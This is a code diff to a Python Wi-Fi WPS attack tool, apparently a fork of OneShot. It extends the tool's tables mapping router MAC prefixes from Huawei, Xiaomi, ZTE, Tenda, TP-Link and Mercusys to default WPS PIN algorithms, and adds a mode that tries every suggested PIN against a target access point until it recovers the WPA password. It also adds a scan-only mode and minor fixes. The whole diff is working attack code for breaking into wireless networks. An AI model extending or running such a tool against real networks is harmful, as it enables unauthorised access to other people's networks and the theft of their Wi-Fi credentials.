@@ -127,7 +127,9 @@ def save_entry(ssid, pin, psk, file_path="store/FARHAN-Shot_crack_data.txt"):
     """
     try:
         if not os.path.exists(file_path):
-            os.makedirs(os.path.dirname(file_path), exist_ok=True)
+            dir_name = os.path.dirname(file_path)
+            if dir_name:
+                os.makedirs(dir_name, exist_ok=True)
             open(file_path, 'w').close()
 
         now = datetime.now()
@@ -611,7 +613,14 @@ class WPSpin:
             'pinOnlime': ('D4BF7F', 'F8C091', '144D67', '784476', '0014D1'),
             'pinEdimax': ('801F02', '00E04C'),
             'pinThomson': ('002624', '4432C8', '88F7C7', 'CC03FA'),
-            'pinHG532x': ('00664B', '086361', '087A4C', '0C96BF', '14B968', '2008ED', '2469A5', '346BD3', '786A89', '88E3AB', '9CC172', 'ACE215', 'D07AB5', 'CCA223', 'E8CD2D', 'F80113', 'F83DFF'),
+            'pinHG532x': ('00664B', '086361', '087A4C', '0C96BF', '14B968', '2008ED', '2469A5', '346BD3', '786A89', '88E3AB', '9CC172', 'ACE215', 'D07AB5', 'CCA223', 'E8CD2D', 'F80113', 'F83DFF',
+                          # Huawei newer OUIs (HG532x compatible)
+                          '28D127', '04F938', '2C9EFC', '284ED7', '485754', '48AD08', '48DB50',
+                          '4C8B5D', '4CBB58', '54511B', '583450', '600960', '640980', '700DB3',
+                          '70BA0D', '7C6097', '880397', '8C1645', '90674A', '98E7F4', '9C37F4',
+                          'A0808F', 'A89FEC', 'B4430D', 'BC7670', 'C47D46', 'C8D15E', 'CC96A0',
+                          'D065CA', 'D4202B', 'D46AA8', 'D8490B', 'DC096E', 'E01E0A', 'E4A8B6',
+                          'E8088B', 'F0D5BF', 'F44C7F', 'F48E92', 'FC48EF'),
             'pinH108L': ('4C09B4', '4CAC0A', '84742A4', '9CD24B', 'B075D5', 'C864C7', 'DC028E', 'FCC897'),
             'pinONO': ('5C353B', 'DC537C'),
             # TrendNet routers
@@ -627,6 +636,34 @@ class WPSpin:
                               '743170', '849CA6', '880355', '9C80DF', 'A8D3F7',
                               'D0052A', 'D463FE'),
         }
+        # ── Additional OUI-to-algorithm mappings (newer vendors) ──────────────
+        extra = {
+            # Xiaomi / Redmi routers — pin24 algorithm
+            'pin24': ('50EC50', 'A45D36', 'F8A45F', '8C97EA', 'C46AB7', '6C5C14',
+                      'FC644F', '28E31F', '58441F', '64B473', '78DBCA', '8C97EA',
+                      'A0286C', 'AC2374', 'B0E235', 'D46E5C', 'F048EF', 'F0B429',
+                      # ZTE newer OUIs — pin24
+                      'B07560', 'E89E0C', '8016F9', '9876B4', 'F43E4B', 'AC97E4',
+                      'C0E0BF', '5C5A9D', '7C4CAD', 'A4A770', 'BC7B72', 'BC8670',
+                      # Tenda newer OUIs — pin24
+                      '1C87F4', '78C1A7', '50D4F7', '18E829', '3C1883', '54E061',
+                      'A0F477', 'C8B5AD', 'D486BC', 'F4928F',
+                      # TP-Link newer OUIs — pin24
+                      '18D6C7', '30DE4B', '54A7C1', 'B4B024', 'C4E984', 'F4F26D',
+                      '50C7BF', 'AC84C6', 'E02BE9', 'A42BB0', '54C80F', '8CCEA1',
+                      '28EE52', 'C025E9', '60E327', '50BD5F', 'D46A6A', 'F81A67',
+                      # Mercusys OUIs — pin24
+                      '1C61B4', '60D2CF', '98DAFF', '74DADA'),
+            # Mercusys / TP-Link budget — pinEmpty (often blank WPS PIN)
+            'pinEmpty': ('1C61B4', '60D2CF', '98DAFF',
+                         # Some ZTE ISP routers also ship with empty PIN
+                         'E89E0C', '8016F9', 'F43E4B',
+                         # Some Tenda models
+                         '1C87F4', '50D4F7'),
+        }
+        for algo_id, new_masks in extra.items():
+            if algo_id in algorithms:
+                algorithms[algo_id] = algorithms[algo_id] + new_masks
         res = []
         for algo_id, masks in algorithms.items():
             if mac.startswith(masks):
@@ -1273,7 +1310,7 @@ class Companion:
         print(f"{ok} {cyan}AP SSID:{reset} {white}{essid}{reset}")
         print(f"{green}{'='*50}{reset}\n")
         save_entry(
-            ssid=essid,
+            ssid=essid or '(unknown)',
             pin=wps_pin,
             psk=wpa_psk
         )
@@ -1495,7 +1532,7 @@ class Companion:
                 time.sleep(delay)
         return False
 
-    def smart_bruteforce(self, bssid, start_pin=None, delay=None):
+    def smart_bruteforce(self, bssid, start_pin=None, delay=None, loop=False):
         if (not start_pin) or (len(start_pin) < 4):
             # Trying to restore previous session
             try:
@@ -1528,8 +1565,30 @@ class Companion:
             with open(filename, 'w') as file:
                 file.write(self.bruteforce.mask)
             print('[i] Session saved in {}'.format(filename))
-            if args.loop:
+            if loop:
                 raise KeyboardInterrupt
+
+    def try_all_pins(self, bssid, ssid=None, pixiemode=False, showpixiecmd=False, pixieforce=False):
+        """Try every suggested PIN for this BSSID automatically, one by one."""
+        pins = self.generator.getSuggested(bssid)
+        if not pins:
+            print(f'{err} No suggested PINs found for {bssid} — falling back to 12345670')
+            pins = [{'pin': '12345670', 'name': 'Fallback'}]
+        print(f'{info} Auto-trying {len(pins)} suggested PIN(s) for {bssid}…')
+        for i, pin_entry in enumerate(pins):
+            pin = pin_entry['pin']
+            name = pin_entry['name']
+            if not pin:
+                print(f'{info} [{i+1}/{len(pins)}] Skipping empty PIN entry ({name})')
+                continue
+            print(f'{info} [{i+1}/{len(pins)}] {name}: {pin}')
+            self.single_connection(bssid=bssid, ssid=ssid, pin=pin,
+                                   pixiemode=pixiemode, showpixiecmd=showpixiecmd,
+                                   pixieforce=pixieforce)
+            if self.connection_status.status == 'GOT_PSK':
+                return True
+        print(f'{warn} None of the {len(pins)} suggested PIN(s) worked for {bssid}.')
+        return False
 
     def cleanup(self):
         """ Cleanup method to close resources and remove temporary files. """
@@ -1816,9 +1875,13 @@ Advanced arguments:
     --mtk-wifi               : Activate MediaTek Wi-Fi interface driver on startup and deactivate it on exit
                                (for internal Wi-Fi adapters implemented in MediaTek SoCs). Turn off Wi-Fi in the system settings before using this.
     -v, --verbose            : Verbose output
+    -T, --try-all            : Automatically try all suggested PINs for the target AP one by one
+    -S, --scan-only          : Scan for WPS-enabled networks and display results, then exit
 
 Example:
     %(prog)s -i wlan0 -b 00:90:4C:C1:AC:21 -K
+    %(prog)s -i wlan0 -b 00:90:4C:C1:AC:21 -T
+    %(prog)s -i wlan0 -S
 """
 
 
@@ -1917,6 +1980,16 @@ if __name__ == '__main__':
         action='store_true',
         help='Verbose output'
         )
+    parser.add_argument(
+        '-T', '--try-all',
+        action='store_true',
+        help='Automatically try all suggested PINs for the target AP one by one'
+    )
+    parser.add_argument(
+        '-S', '--scan-only',
+        action='store_true',
+        help='Scan for WPS-enabled networks and display results, then exit'
+    )
 
     args = parser.parse_args()
 
@@ -1948,6 +2021,16 @@ if __name__ == '__main__':
             companion = Companion(args.interface, args.write, print_debug=args.verbose)
             if args.pbc:
                 companion.single_connection(pbc_mode=True)
+            elif args.scan_only:
+                try:
+                    with open(args.vuln_list, 'r', encoding='utf-8') as file:
+                        vuln_list = file.read().splitlines()
+                except FileNotFoundError:
+                    vuln_list = []
+                scanner = WiFiScanner(args.interface, vuln_list)
+                print(f'{info} Scan-only mode — displaying WPS networks, no attack will be run.')
+                scanner.iw_scanner()
+                break
             else:
                 if not args.bssid:
                     try:
@@ -1966,7 +2049,12 @@ if __name__ == '__main__':
                 if args.bssid:
                     companion = Companion(args.interface, args.write, print_debug=args.verbose)
                     if args.bruteforce:
-                        companion.smart_bruteforce(args.bssid, args.pin, args.delay)
+                        companion.smart_bruteforce(args.bssid, args.pin, args.delay, loop=args.loop)
+                    elif args.try_all:
+                        companion.try_all_pins(bssid=args.bssid, ssid=getattr(args, 'ssid', None),
+                                               pixiemode=args.pixie_dust,
+                                               showpixiecmd=args.show_pixie_cmd,
+                                               pixieforce=args.pixie_force)
                     else:
                         companion.single_connection(bssid=args.bssid, ssid=getattr(args, 'ssid', None),
                                                     pin=args.pin, pixiemode=args.pixie_dust,
